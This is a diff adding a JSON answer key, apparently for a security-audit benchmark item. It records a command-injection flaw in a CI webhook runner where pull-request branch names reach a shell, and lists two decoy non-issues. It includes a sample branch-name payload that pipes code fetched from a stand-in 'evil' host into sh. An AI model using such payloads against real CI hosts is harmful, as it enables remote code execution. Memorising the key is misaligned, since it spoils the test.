@@ -1,0 +1,16 @@
+{
+  "id": "sa-03",
+  "clean": false,
+  "items": [
+    {
+      "id": "D1",
+      "what": "Command injection from the pull_request webhook: pr['head']['ref'] (the branch name, chosen by whoever opens the pull request, forks included) is formatted into a shell string run with subprocess.run(..., shell=True), so a branch named like x;curl${IFS}evil|sh runs commands on the CI host; the HMAC signature does not help because GitHub signs attacker-chosen content",
+      "where": "ci/hooks.py on_event() -> ci/runner.py build_branch(), the script f-string and subprocess.run(script, shell=True)",
+      "proof": "git allows ; $ { } | in ref names; build_branch puts branch unquoted into f\"cd {REPO_DIR} && git checkout --force origin/{branch} && make ci\" and runs it with shell=True"
+    }
+  ],
+  "traps": [
+    "ci/runner.py fetch() calls subprocess.run with an argument list and no shell; it is not command injection",
+    "ci/store.py builds every query with ? placeholders (including get() fed by the id query parameter); it is not SQL injection"
+  ]
+}
